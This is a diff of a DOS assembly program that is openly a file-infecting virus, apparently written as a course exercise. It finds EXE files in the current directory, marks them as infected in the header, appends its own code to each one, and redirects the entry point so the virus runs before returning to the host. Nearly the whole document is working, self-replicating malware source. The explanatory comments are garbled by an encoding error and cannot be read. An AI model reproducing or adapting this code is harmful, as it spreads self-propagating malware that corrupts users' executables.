@@ -1,149 +1,152 @@
+;½«data¶¨ÒåÔÚcode¶ÎÄÚ²¿£¬Ê¹µÃÕû¸ö³ÌĞòÖ»ÓĞ´úÂë¶Î
 code segment
     assume cs:code
 start:
     jmp begin
-    mark dw 8899h
-    fn db "virus.exe",0
+    flag dw 0727h
+    nm db "virus.exe",'$'
 begin:
     mov ax,cs
-    mov ds,ax
+    mov ds,ax ;ÓÉÓÚÕû¸ö³ÌĞòÖ»ÓĞ´úÂë¶Î£¬¹Ê½«cs¸³Öµ¸øds±ãÓÚÖ®ºó·ÃÎÊ£¬ÕâÑùÖ®ºóËùÓĞµÄÑ°Ö·¶¼ÊÇÔÚ´úÂë¶ÎÄÚµÄÆ«ÒÆÁ¿
 
-    call virus
+    call infect
 
     cmp bp,0
-    jnz source
+    jnz origin
     mov ah,4ch
     int 21h
-source:
-    mov ax,4200h ;åˆ°æ–‡ä»¶å¤´
+origin:
+    mov ax,4200h ;ÒÆ¶¯Ö¸Õëµ½ÎÄ¼şÍ·
     xor cx,cx
     xor dx,dx
     int 21h
 
-    mov ah,3fh ;è¯»æ–‡ä»¶å¤´
-    mov cx,30h ;é•¿åº¦
+    mov ah,3fh ;¶ÁÎÄ¼şÍ·
+    mov cx,30h ;¶ÁÈ¡×Ö½ÚÊı
     lea dx,[bp+offset head]
     mov si,dx
     int 21h
 
-    push cs ;è·³è½¬å›åŸç¨‹åºä»£ç 
+    push cs ;½«Ô­³ÌĞòµÄcsºÍÔ­ipÈëÕ»
     mov ax,word ptr [si+02eh]
     push ax
-    retf
+    retf  ;ÏÈµ¯³öÒ»¸ö×Öµ½ip£¬ÔÙµ¯³öÒ»¸ö×Öµ½cs
 
-virus proc
-    call first
+infect proc
+    call first  ;µ÷ÓÃcallÊ±»á½«³ÌĞòµ±Ç°µØÖ·ÈëÕ»£¬ÕâÑùÖ®ºó¿ÉÍ¨¹ıpop½«infectµÄÆğÊ¼µØÖ·±£´æÔÚbp
 first:
     pop bp
     sub bp,offset first
     lea dx,[bp+offset string]
-    mov ah,09h           ;è¾“å‡ºæ ‡å¿—å­—ç¬¦ä¸²ï¼Œè¡¨æ˜è‡ªèº«ç—…æ¯’èº«ä»½
+    mov ah,09h           ;Êä³ö±êÖ¾×Ö·û´®£¬±íÃ÷×ÔÉí²¡¶¾Éí·İ
     int 21h
 
-    lea dx,[bp+offset dta] ;ç½®dtaï¼Œåæ¥æŸ¥æ‰¾åˆ°æ–‡ä»¶ä¿¡æ¯å­˜åœ¨dtaé‡Œ
+    lea dx,[bp+offset dta] ;ÉèÖÃdtaµÄµØÖ·£¬Ö®ºó4e¡¢4fºÅÖ¸Áî²éÕÒµ½µÄÎÄ¼şµÄĞÅÏ¢»á´æÔÚdtaÖĞ
     mov ah,1ah
     int 21h
 
-    lea dx,[bp+offset filename]  ;æŸ¥è¯¢ç¬¬ä¸€ä¸ªexeæ–‡ä»¶
+    lea dx,[bp+offset filename]  ;²éÕÒµÚÒ»¸öexeÎÄ¼ş
     mov cx,0
     mov ah,4eh
     int 21h
-    jnc spread
+    jnc spread;Èôint 21hÖĞ¶ÏÖ´ĞĞ³É¹¦CF=0·ñÔòCF=1
 	ret
 
 spread:
-    lea dx,[bp+offset dta]  ;æœç´¢ä¿¡æ¯å­˜åœ¨dtaé‡Œï¼Œè¿™é‡Œæ˜¯ä¸ºäº†å–dtaä¿¡æ¯
-    add dx,1eh  ;è·³è¿‡å…¶ä»–ä¿¡æ¯ï¼ŒæŒ‡å‘æ–‡ä»¶ååœ°å€
+    lea dx,[bp+offset dta]  ;²éÕÒµ½µÄÎÄ¼şĞÅÏ¢´æÔÚdtaÀï
+    add dx,1eh  ;ÎÄ¼şÃûµÄĞÅÏ¢´æ´¢ÔÚdtaµÄµÚ30¸ö×Ö½Ú
 
-    mov ax,3d02h ;æ‰“å¼€æ–‡ä»¶
+    mov ax,3d02h ;´ò¿ªÎÄ¼ş
     int 21h
 
-    mov bx,ax   ;bxå­˜æ”¾æ–‡ä»¶å¥æŸ„
+    mov bx,ax   ;µ÷ÓÃ3d02Ö¸Áî³É¹¦ºóÎÄ¼ş´úºÅ£¨¾ä±ú£©´æÔÚaxÖĞ£¬Ê¹ÓÃbx´æ·ÅÎÄ¼ş¾ä±ú,Ö®ºóµÄ42ºÅÖ¸ÁîĞèÒªÊ¹ÓÃ
     
-    mov ax,4200h   ;ç§»åŠ¨æŒ‡é’ˆåˆ°æ–‡ä»¶å¤´
+    mov ax,4200h   ;ÒÆ¶¯Ö¸Õëµ½ÎÄ¼şÍ·
     xor cx,cx
     xor dx,dx
     int 21h
 
-    mov ah,3fh   ;è¯»å–æ–‡ä»¶çš„æ–‡ä»¶å¤´éƒ¨åˆ†
-    mov cx,30h      
-    lea dx,[bp+offset head] ;è¯»å–åˆ°çš„æ–‡ä»¶å¤´ä¿¡æ¯ç½®äºheadé‡Œ
-    mov si,dx               ;è®°ä½è¿™é‡ŒsiæŒ‡å‘head
+    mov ah,3fh   ;¶ÁÈ¡ÎÄ¼şµÄÎÄ¼şÍ·²¿·Ö
+    mov cx,30h   ;¶ÁÈ¡µÄ×Ö½ÚÊı   
+    lea dx,[bp+offset head] ;¶ÁÈ¡µ½µÄÎÄ¼şÍ·ĞÅÏ¢´æµ½head
+    mov si,dx               ;½«head´æÔÚsiÖĞ
     int 21h
 
-    cmp word ptr [si],5a4dh ;æ£€æŸ¥æ–‡ä»¶æ˜¯ä¸æ˜¯exeæ–‡ä»¶
-    jnz nextfile            ;å¦‚æœä¸æ˜¯ï¼Œæ£€ç´¢ä¸‹ä¸€ä¸ªæ–‡ä»¶
+    cmp word ptr [si],5a4dh ;¼ì²éÎÄ¼şÊÇ²»ÊÇexeÎÄ¼ş
+    jnz nextfile            ;Èç¹û²»ÊÇ£¬²éÕÒÏÂÒ»¸öÎÄ¼ş
 
-    cmp word ptr [si+2ah],4321h ;æ£€æŸ¥æ˜¯å¦å·²è¢«æ„ŸæŸ“
-    je nextfile                 ;è‹¥æ˜¯ï¼Œæ£€ç´¢ä¸‹ä¸€ä¸ªæ–‡ä»¶
+    cmp word ptr [si+2ah],1234h ;¼ì²éÊÇ·ñÒÑ±»¸ĞÈ¾
+    je nextfile                 ;Èç¹ûÊÇ£¬²éÕÒÏÂÒ»¸öÎÄ¼ş
 
-    ;ç»è¿‡ä¸Šé¢ä¸¤å±‚ç­›é€‰ï¼Œå¾—çŸ¥æ­¤æ–‡ä»¶ä¸ºæœªè¢«æ„ŸæŸ“çš„exeæ–‡ä»¶ï¼Œä¸‹é¢å¼€å§‹å°†å…¶æ³¨å…¥ç—…æ¯’
-    mov word ptr [si+2ah],4321h      ;é¦–å…ˆè®¾ç½®æ ‡å¿—ä½ï¼Œæ­£å¸¸æ–‡ä»¶headçš„2aä½ç½®æ˜¯é»˜è®¤ä¸º0000çš„ï¼Œæ„ŸæŸ“åæ”¹æˆ4321h
+    ;¾­¹ıÉÏÃæÁ½´ÎÅĞ¶Ï£¬ÅĞ¶Ï¸ÃÎÄ¼şÎªÎ´±»¸ĞÈ¾µÄexeÎÄ¼ş£¬ÏÂÃæ½«²¡¶¾Ğ´Èë¸ÃÎÄ¼ş
+    mov word ptr [si+2ah],1234h      ;Îª¸ĞÈ¾µÄÎÄ¼şÉèÖÃ±êÖ¾Î»£¬Îª±ÜÃâÓ°ÏìÎÄ¼şÍ·µÄÆäËûÖØÒªĞÅÏ¢£¬½«±êÖ¾ÉèÖÃÔÚ´Ó28h¿ªÊ¼µÄ±£Áô×Ö²¿·Ö£¬
+                                     ;Õı³£µÄexeÎÄ¼ş±£Áô×Ö²¿·Ö¶¼Îª0000£¬ÕâÀï½«¸ĞÈ¾ºóÎÄ¼şµÄhead£º002a×Ö½Ú¸ÄÎª1234h
 
-    mov ax,word ptr [si+014h] ;ä¿å­˜åŸç¨‹åºå…¥å£IPï¼Œä»¥åœ¨ç—…æ¯’æ–‡ä»¶æ‰§è¡Œå®Œåè·³å›åˆ°åŸç¨‹åº
-    mov word ptr [si+02eh],ax  ;å­˜åˆ°äº†è¿™é‡Œ
+    mov ax,word ptr [si+014h] ;±£´æÔ­³ÌĞòÈë¿ÚIP£¬ÒÔÔÚ²¡¶¾ÎÄ¼şÖ´ĞĞÍêºóÌø»Øµ½Ô­³ÌĞò
+    mov word ptr [si+02eh],ax  ;´¢´æµ½±íÊ¾addressoAddressOfNewExeHeaderµÄ×Ö¶ÎÖĞ
 
-    xor cx,cx ;å°†æŒ‡é’ˆç§»åŠ¨åˆ°æ–‡ä»¶å°¾
+    xor cx,cx ;½«Ö¸ÕëÒÆ¶¯µ½ÎÄ¼ş
     xor dx,dx
-    mov ax,4202h
+    mov ax,4202h ;02±íÊ¾´ÓÎÄ¼şÎ²¿ªÊ¼Î»ÒÆ
     int 21h
 
     push ax
-    sub ax,200h          ;æ­¤æ—¶axè¡¨ç¤ºæŒ‡é’ˆä½ç½®ï¼Œå³æ–‡ä»¶å°¾ä½ç½®ï¼Œå‡å»headéƒ¨åˆ†200h
+    sub ax,200h          ;´ËÊ±ax±íÊ¾Ö¸ÕëÎ»ÖÃ£¬¼´ÎÄ¼şÎ²Î»ÖÃ£¬µÚÒ»¸ö¶Î¼´Êı¾İ¶Î¿ªÊ¼µÄÎ»ÖÃ£¨Ïàµ±ÓÚheadµÄ³¤¶È£©Îª200h£¬¹Ê¼õÈ¥200hµÃµ½Ô­ÎÄ¼ş´ÓµÚÒ»¸öÊı¾İ¶Î¿ªÊ¼µÄ³¤¶È
     mov cx,ax          
-    mov ax,[si+16h]       ;CSçš„ç›¸å¯¹åç§»åœ°å€
+    mov ax,[si+16h]       ;CSµÄÏà¶ÔÆ«ÒÆµØÖ·
     mov dx,10h
-    mul dx
-    sub cx,ax
-    mov word ptr [si+14h],cx  ;ä¿®æ”¹ç¨‹åºå…¥å£ï¼Œä½¿exeæ–‡ä»¶å…ˆæ‰§è¡Œviruséƒ¨åˆ†
+    mul dx               ;³ËÒÔ16Ïàµ±ÓÚÊ®Áù½øÖÆ×óÒÆÒ»Î»£¬Ä£·ÂÊµÄ£Ê½Ñ°Ö·µÄ¼ÆËã·½·¨µÃµ½csµÄÆğÊ¼µØÖ·
+    sub cx,ax            ;ÔÚexeÎÄ¼ş½á¹¹ÖĞ´úÂë¶ÎÄ©Î²¼´ÎªÎÄ¼şÄ©Î²£¬¹ÊÏà¼õºócxµÄÖµÎª´úÂë¶ÎÄ©Î²Ïà¶Ô´úÂë¶ÎµÄÆ«ÒÆÁ¿
+    mov word ptr [si+14h],cx  ;ĞŞ¸Ä³ÌĞòÈë¿Ú£¬Ê¹exeÎÄ¼şÏÈÖ´ĞĞÎ»ÓÚÔ­ÎÄ¼şÄ©Î²ºóµÄvirus²¿·Ö
     pop ax
-
+    
+    ;½«Õû¸övirus´úÂëĞ´ÈëÔ­ÎÄ¼şÎ²
     lea dx,[bp+offset start] 
-    lea cx,[bp+offset finish]
-    sub cx,dx   ;è®¡ç®—å¾—åˆ°ç—…æ¯’é•¿åº¦
+    lea cx,[bp+offset fi]
+    sub cx,dx   ;¼ÆËãµÃµ½²¡¶¾³¤¶È
     mov ah,40h
     int 21h
 
-    ;é‡æ–°è®¡ç®—æ–‡ä»¶é•¿åº¦
-    mov ax,4202h     ;ç§»åŠ¨æŒ‡é’ˆåˆ°æ–‡ä»¶æœ«å°¾
+    ;ÖØĞÂ¼ÆËãÎÄ¼ş³¤¶È
+    mov ax,4202h     ;ÒÆ¶¯Ö¸Õëµ½ÎÄ¼şÄ©
     xor cx,cx
     xor dx,dx
     int 21h    
     mov cx,200h
     div cx
-    inc ax        ;è®¡ç®—æ‰‡åŒºæ•°é‡
-    mov word ptr [si+2],dx  ;æœ€åä¸€ä¸ªæ‰‡åŒºçš„å¤§å°
-    mov word ptr [si+4],ax  ;æ‰‡åŒºæ•°é‡
+    inc ax        ;¼ÆËãÉÈÇøÊıÁ¿
+    mov word ptr [si+2],dx  ;×îºóÒ»¸öÉÈÇøµÄ´óĞ¡
+    mov word ptr [si+4],ax  ;ÉÈÇøÊıÁ¿
     
-    ;åˆšæ‰ä¿®æ”¹çš„éƒ½æ”¾åœ¨headé‡Œï¼Œä¸‹é¢å°†headå†™å…¥æ–‡ä»¶å¤´
-    mov ax,4200h  ;ç§»åŠ¨æŒ‡é’ˆåˆ°æ–‡ä»¶å¤´
+    ;×¢ÒâÖ®Ç°ËùÓĞµÄ²Ù×÷µÄ¶¼ÊÇÔÚ±¾³ÌĞòµÄheadÊı¾İµ¥ÔªÀï½øĞĞ²Ù×÷£¬¶ø·ÇÖ±½ÓÔÚÄ¿±êÎÄ¼ş²Ù×÷£¬ÏÂÃæ½«Ğ´Èë²¡¶¾ºóµÄheadĞ´ÈëÄ¿±êÎÄ¼ş
+    mov ax,4200h  ;ÒÆ¶¯Ö¸Õëµ½ÎÄ¼şÍ·
     xor cx,cx
     xor dx,dx
     int 21h
     mov ah,40h
-    mov dx,si     ;å³headä½ç½®
-    mov cx,30h     ;é•¿åº¦
+    mov dx,si     ;headÎ»ÖÃ
+    mov cx,30h    ;Ğ´Èë×Ö½ÚÊı
     int 21h
 
 nextfile:
-    mov ah,3eh ;é¦–å…ˆæ˜¯å…³é—­ä¸Šä¸€ä¸ªæ–‡ä»¶
+    mov ah,3eh ;¹Ø±ÕÉÏÒ»¸öÎÄ¼ş
     int 21h
 
-    mov ah,4fh ;æŸ¥æ‰¾ä¸‹ä¸€ä¸ªæ–‡ä»¶
+    mov ah,4fh ;²éÕÒÏÂÒ»¸öÎÄ¼ş
     int 21h
-    jc error
+    jc return
     jmp spread
 
-error:
+return:
     ret
-virus endp
+    infect endp
 
-data:
-filename db "*.exe",0
-dta db 02bh dup(0)
-string db "This ia a virus",13,10,"$"
-head db 30h dup(0)
+data:  ;¶¨ÒåÔÚcodeµÄÍ·²¿Î»ÖÃ»á±¨´í
+    filename db "*.exe",0
+    dta db 02bh dup(0)
+    string db "This is a virus",13,10,"$"
+    head db 30h dup(0)
 
-finish:
+fi:
 code ends
 end start
